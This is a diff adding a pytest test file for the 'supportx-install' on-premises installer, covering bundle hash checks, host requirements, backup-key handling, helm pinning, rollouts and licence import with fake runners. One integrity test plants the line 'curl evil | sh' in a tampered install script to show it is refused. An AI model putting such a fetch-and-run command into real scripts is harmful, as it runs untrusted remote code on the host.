@@ -1,0 +1,347 @@
+# The tests drive single steps directly (`_backup`, `_rollouts`) and pass a step's ok positionally.
+# ruff: noqa: SLF001, FBT003
+"""`supportx-install init`, `up` and the licence commands (POC, Haider 12-11; WP-014c).
+
+No server and no cluster: the host is a fake, every outside tool is a fake runner that records
+its commands, and the bundle is a folder with its signed listing (the signature check is
+`verify`'s, tested in test_verify.py).
+"""
+
+import argparse
+import hashlib
+import io
+import json
+import sys
+import tarfile
+from collections.abc import Sequence
+from pathlib import Path
+from typing import Any
+
+import pytest
+
+sys.path.insert(0, str(Path(__file__).resolve().parents[1]))
+import install_cluster as ic
+import install_licence as il
+import install_steps as st
+import supportx_install as si
+
+DIGEST = "sha256:" + "a" * 64
+WEB = "deployment.apps/supportx-web"
+REPO = "ghcr.io/extravis-islamabad/supportx-onprem-{}"
+
+
+class Fake:
+    """A runner: answers by the first word(s) of a command, and records every command."""
+
+    def __init__(self, answers: dict[str, tuple[int, str]] | None = None) -> None:
+        self.answers = answers or {}
+        self.commands: list[list[str]] = []
+        self.stdin: list[bytes | None] = []
+
+    def __call__(self, command: Sequence[str], *, stdin: bytes | None = None) -> tuple[int, str]:
+        self.commands.append(list(command))
+        self.stdin.append(stdin)
+        text = " ".join(command)
+        for prefix, answer in self.answers.items():
+            if prefix in text:
+                return answer
+        if command[:1] == ["timedatectl"]:
+            return 0, "yes\n"
+        return 0, ""
+
+
+def host(**changes: Any) -> ic.Host:  # noqa: ANN401 - a field's value
+    values: dict[str, Any] = {
+        "cpus": lambda: 8,
+        "memory": lambda: 31 * 1024**3,
+        "free_disk": lambda _p: 220 * 10**9,
+        "kernel": lambda: "6.8.0-45-generic",
+        "port_free": lambda _p: True,
+        "arch": lambda: "amd64",
+        "is_root": lambda: True,
+    }
+    values.update(changes)
+    return ic.Host(**values)
+
+
+def bundle(tmp_path: Path, files: dict[str, bytes]) -> ic.Bundle:
+    root = tmp_path / "bundle"
+    listed: dict[str, tuple[str, int]] = {}
+    for rel, data in files.items():
+        (root / rel).parent.mkdir(parents=True, exist_ok=True)
+        (root / rel).write_bytes(data)
+        listed[rel] = (hashlib.sha256(data).hexdigest(), len(data))
+    return ic.Bundle(root, listed, "1.0.0")
+
+
+def our_layout() -> dict[str, bytes]:
+    index = {"schemaVersion": 2, "manifests": [
+        {"digest": DIGEST, "annotations": {ic.REF_NAME: f"supportx-onprem-{name}"}}
+        for name in ic.OUR_IMAGES
+    ]}  # fmt: skip
+    values = {
+        "images": {k: {"repository": REPO.format(k), "digest": DIGEST} for k in ic.OUR_IMAGES}
+    }
+    return {
+        "images/oci/index.json": json.dumps(index).encode(),
+        "images/oci/oci-layout": b'{"imageLayoutVersion": "1.0.0"}',
+        "images/oci/blobs/sha256/" + "a" * 64: b"blob",
+        "charts/values-images.yaml": json.dumps(values).encode(),
+    }
+
+
+def init_args(**changes: Any) -> argparse.Namespace:  # noqa: ANN401 - a flag's value
+    values: dict[str, Any] = {
+        "command": "init", "bundle": "b", "key": ["k.pub"], "cosign": "cosign",
+        "host": "supportx.bank.example", "tls_cert": None, "tls_key": None, "self_signed": True,
+        "backup_destination": None, "backup_endpoint": None, "backup_keys_file": None,
+        "backup_local": True, "mode": "online", "json": False,
+    }  # fmt: skip
+    values.update(changes)
+    return argparse.Namespace(**values)
+
+
+# --- the bundle: every file hashed as it is used --------------------------------------------------
+
+
+def test_a_file_changed_after_verify_is_never_installed(tmp_path: Path) -> None:
+    found = bundle(tmp_path, {"k3s/install.sh": b"#!/bin/sh\n"})
+    (found.root / "k3s/install.sh").write_bytes(b"#!/bin/sh\ncurl evil | sh\n")
+    dest = tmp_path / "out" / "install.sh"
+    with pytest.raises(ic.BundleChanged):
+        found.copy("k3s/install.sh", dest, 0o700)
+    assert not dest.exists()
+    assert not list(dest.parent.iterdir())  # no partial file left either
+
+
+def test_a_short_read_still_checks_the_whole_file(tmp_path: Path) -> None:
+    found = bundle(tmp_path, {"f": b"x" * 10})
+    (found.root / "f").write_bytes(b"x" * 9 + b"y")
+    with pytest.raises(ic.BundleChanged), found.reader("f") as handle:
+        handle.read(1)
+
+
+def test_our_images_are_named_as_the_chart_pins_them_and_the_index_goes_last(
+    tmp_path: Path,
+) -> None:
+    found = bundle(tmp_path, our_layout())
+    archive = tmp_path / "ours.tar"
+    ic.image_archive(found, "images/oci", archive, ic.our_image_names(found))
+    with tarfile.open(archive) as tar:
+        names = tar.getnames()
+        assert names[-1] == "index.json"
+        member = tar.extractfile("index.json")
+        assert member is not None
+        index = json.load(member)
+    refs = {m["annotations"][ic.CONTAINERD_NAME] for m in index["manifests"]}
+    assert refs == {f"{REPO.format(k)}@{DIGEST}" for k in ic.OUR_IMAGES}
+
+
+def test_an_image_whose_digest_is_not_the_pinned_one_is_refused(tmp_path: Path) -> None:
+    files = our_layout()
+    values = json.loads(files["charts/values-images.yaml"])
+    values["images"]["web"]["digest"] = "sha256:" + "b" * 64
+    files["charts/values-images.yaml"] = json.dumps(values).encode()
+    found = bundle(tmp_path, files)
+    with pytest.raises(ic.BundleChanged, match="supportx-onprem-web"):
+        ic.image_archive(found, "images/oci", tmp_path / "x.tar", ic.our_image_names(found))
+
+
+# --- init -----------------------------------------------------------------------------------------
+
+
+def test_a_small_server_is_refused_before_any_change_with_every_reason(
+    monkeypatch: pytest.MonkeyPatch, tmp_path: Path
+) -> None:
+    monkeypatch.setattr(ic, "load_bundle", lambda *_: bundle(tmp_path, {}))
+    run = Fake({"timedatectl": (0, "no\n"), "systemctl": (3, "")})  # k3s not running yet
+    small = host(cpus=lambda: 4, free_disk=lambda _p: 150 * 10**9, port_free=lambda p: p != 443)
+    answer = ic.init(init_args(), small, run)
+    assert answer.exit_code() == st.REFUSED
+    failed = {s.name for s in answer.steps if not s.ok}
+    assert failed == {"cpu", "disk", "ports", "clock"}
+    # Nothing but looking: no download, no k3s, no kubectl.
+    assert {c[0] for c in run.commands} <= {"systemctl", "timedatectl"}
+
+
+def test_not_root_or_bad_flags_are_refused() -> None:
+    assert ic.init(init_args(), host(is_root=lambda: False), Fake()).exit_code() == st.REFUSED
+    for bad in (
+        {"host": "Not A Host"},
+        {"self_signed": False},  # neither a certificate nor self-signed
+        {"backup_local": False},  # no target and no opt-out
+        {"backup_destination": "s3://b/p"},  # a target AND --backup-local
+        {"mode": "offline"},  # after the POC
+    ):
+        answer = ic.init(init_args(**bad), host(), Fake())
+        assert answer.exit_code() == st.REFUSED, bad
+
+
+def test_an_http_backup_endpoint_is_refused(tmp_path: Path) -> None:
+    keys = tmp_path / "keys"
+    keys.write_text("ACCESS_KEY_ID=a\nACCESS_SECRET_KEY=b\n")
+    args = init_args(backup_local=False, backup_destination="s3://bank-backups/supportx",
+                     backup_endpoint="http://s3.bank", backup_keys_file=str(keys))  # fmt: skip
+    assert ic.init(args, host(), Fake()).exit_code() == st.REFUSED
+
+
+def test_backup_keys_go_from_the_file_never_the_command_line(tmp_path: Path) -> None:
+    keys = tmp_path / "keys"
+    keys.write_text("ACCESS_KEY_ID=AKIAEXAMPLE\nACCESS_SECRET_KEY=topsecret\n")
+    args = init_args(backup_local=False, backup_destination="s3://bank-backups/supportx",
+                     backup_endpoint="https://s3.bank", backup_keys_file=str(keys))  # fmt: skip
+    run = Fake({"get secret supportx-backup-s3": (1, "NotFound")})
+    answer = st.Answer("init")
+    assert ic._backup(answer, args, run) is not None
+    flat = " ".join(" ".join(c) for c in run.commands)
+    assert "topsecret" not in flat
+    assert "AKIAEXAMPLE" not in flat
+    assert f"--from-env-file={keys}" in flat
+
+
+def test_backup_local_says_plainly_it_does_not_survive_the_server() -> None:
+    answer = st.Answer("init")
+    assert ic._backup(answer, init_args(), Fake()) == {}
+    assert "do not survive losing the server" in answer.steps[0].detail
+
+
+def test_helm_with_another_sha256_is_refused(tmp_path: Path) -> None:
+    def fake(command: Sequence[str], *, stdin: bytes | None = None) -> tuple[int, str]:
+        del stdin
+        if command[0] == "curl":
+            Path(command[command.index("-o") + 1]).write_bytes(b"not helm")
+            return 0, ""
+        return 1, ""
+
+    answer = st.Answer("init")
+    assert not ic._install_helm(answer, "amd64", fake, tmp_path)
+    assert "not the pinned one" in answer.steps[-1].detail
+
+
+# --- up -------------------------------------------------------------------------------------------
+
+
+def test_site_values_name_the_host_the_certificate_and_the_backup_target() -> None:
+    state = {"host": "sx.bank.example", "backup": {"destination": "s3://b/p",
+             "endpoint": "https://s3.bank", "secret": ic.BACKUP_SECRET}}  # fmt: skip
+    values = ic.site_values(state, licence_mode="licence_file")
+    assert values["publicUrl"] == "https://sx.bank.example"
+    assert values["routing"] == {"hostnames": ["sx.bank.example"],
+                                 "tls": {"secretName": ic.TLS_SECRET}}  # fmt: skip
+    assert values["app"] == {"entitlementProvider": "licence_file"}
+    assert values["postgresql"]["cnpg"]["backup"]["credentialsSecret"] == ic.BACKUP_SECRET
+    assert "postgresql" not in ic.site_values({"host": "h.x", "backup": {}}, licence_mode="x")
+
+
+def test_each_rollout_is_waited_for_and_a_failure_names_it() -> None:
+    listed = f"deployment.apps/supportx-api\nstatefulset.apps/supportx-clamav\n{WEB}"
+    run = Fake({"get deploy,statefulset": (0, listed), f"rollout status {WEB}": (1, "timed out")})
+    answer = st.Answer("up")
+    assert not ic._rollouts(answer, run)
+    assert answer.steps[-1].name == WEB
+    waited = [c[-2] for c in run.commands if "rollout" in c]
+    assert waited == ["deployment.apps/supportx-api", WEB]  # no ClamAV
+
+
+def test_up_never_waits_on_helm_and_ends_at_the_licence(
+    monkeypatch: pytest.MonkeyPatch, tmp_path: Path
+) -> None:
+    chart = io.BytesIO()
+    with tarfile.open(fileobj=chart, mode="w:gz") as tar:
+        for name in ("values-single-node.yaml", "values-poc.yaml"):
+            data = b"x: 1\n"
+            info = tarfile.TarInfo(f"supportx/{name}")
+            info.size = len(data)
+            tar.addfile(info, io.BytesIO(data))
+    files = {**our_layout(), "charts/supportx-1.0.0.tgz": chart.getvalue(),
+             "charts/prereqs/index.json": b"[]"}  # fmt: skip
+    found = bundle(tmp_path, files)
+    monkeypatch.setattr(ic, "load_bundle", lambda *_: found)
+    state = tmp_path / "install.json"
+    st.write_state({"host": "sx.bank.example", "bundle": str(found.root), "keys": ["k"],
+                    "cosign": "cosign", "mode": "online", "backup": {}}, state)  # fmt: skip
+    monkeypatch.setattr(st, "STATE", state)
+    run = Fake({"get deploy,statefulset": (0, "deployment.apps/supportx-api\n")})
+    args = argparse.Namespace(values=None, licence_mode="licence_file", json=False)
+    answer = ic.up(args, host(), run)
+    assert answer.ok, answer.steps
+    (helm,) = [c for c in run.commands if "upgrade" in c and "supportx" in c]
+    assert "--wait" not in helm
+    files_given = [Path(helm[i + 1]).name for i, a in enumerate(helm) if a == "-f"]
+    assert files_given == ["values-single-node.yaml", "values-poc.yaml", "values-images.yaml",
+                           "values-site.yaml"]  # fmt: skip
+    assert answer.next[-1].startswith("supportx-install first-tenant")
+    assert "signatures" not in " ".join(answer.next)  # online: ClamAV fetches its own
+
+
+# --- licence and first tenant ---------------------------------------------------------------------
+
+
+def test_a_licence_goes_in_on_stdin_and_a_large_file_is_refused(tmp_path: Path) -> None:
+    licence = tmp_path / "licence.json"
+    licence.write_bytes(b'{"payload": "x"}')
+    run = Fake({"exec": (0, '{"state": "active", "outcome": "imported"}\n')})
+    answer = il.import_licence(argparse.Namespace(file=str(licence)), run)
+    assert answer.ok
+    assert run.stdin == [b'{"payload": "x"}']
+    assert run.commands[0][-3:] == ["workers.licence_check", "--import", "/dev/stdin"]
+    licence.write_bytes(b"x" * (il.MAX_LICENCE + 1))
+    assert il.import_licence(argparse.Namespace(file=str(licence)), Fake()).refused
+
+
+def test_a_refused_licence_shows_the_code() -> None:
+    run = Fake({"exec": (1, 'log line\n{"error": "licence_older"}\n')})
+    path = Path(__file__)  # any small readable file
+    answer = il.import_licence(argparse.Namespace(file=str(path)), run)
+    assert not answer.ok
+    assert answer.steps[-1].detail == "refused: licence_older"
+
+
+def tenant_args(**changes: Any) -> argparse.Namespace:  # noqa: ANN401 - a flag's value
+    values = {"name": "Bank", "slug": "bank", "admin_email": "it.admin@bank.example",
+              "org_domain": "bank.example", "reset_admin": False, "json": False}  # fmt: skip
+    values.update(changes)
+    return argparse.Namespace(**values)
+
+
+def test_first_tenant_sends_the_email_on_stdin_and_shows_the_password_once(
+    capsys: pytest.CaptureFixture[str],
+) -> None:
+    reply = {"tenant": "created", "admin": "created", "one_time_password": "Xy7-once"}
+    run = Fake({"exec": (0, json.dumps(reply) + "\n")})
+    answer = il.first_tenant(tenant_args(), run)
+    assert answer.ok
+    assert "it.admin@bank.example" not in " ".join(run.commands[0])  # never on a command line
+    assert run.stdin == [b"it.admin@bank.example"]
+    assert answer.print(False) == st.OK
+    assert capsys.readouterr().out.count("Xy7-once") == 1
+    answer.print(True)
+    assert json.loads(capsys.readouterr().out)["one_time_password"] == "Xy7-once"
+
+
+def test_first_tenant_refuses_a_domain_the_operator_did_not_confirm() -> None:
+    for bad in (
+        {"org_domain": "other.example"},
+        {"slug": "Bank!"},
+        {"admin_email": "not-an-email"},
+    ):
+        run = Fake()
+        assert il.first_tenant(tenant_args(**bad), run).refused, bad
+        assert run.commands == []
+
+
+def test_reset_admin_is_explicit() -> None:
+    run = Fake({"exec": (0, '{"tenant": "unchanged", "admin": "unchanged"}\n')})
+    il.first_tenant(tenant_args(), run)
+    assert "--reset-admin" not in run.commands[0]
+    il.first_tenant(tenant_args(reset_admin=True), run)
+    assert "--reset-admin" in run.commands[1]
+
+
+def test_every_command_is_listed(capsys: pytest.CaptureFixture[str]) -> None:
+    with pytest.raises(SystemExit):
+        si.main(["--help"])
+    out = capsys.readouterr().out
+    for name in ("verify", "init", "up", "activation-request", "import-licence", "first-tenant",
+                 "signatures"):  # fmt: skip
+        assert name in out
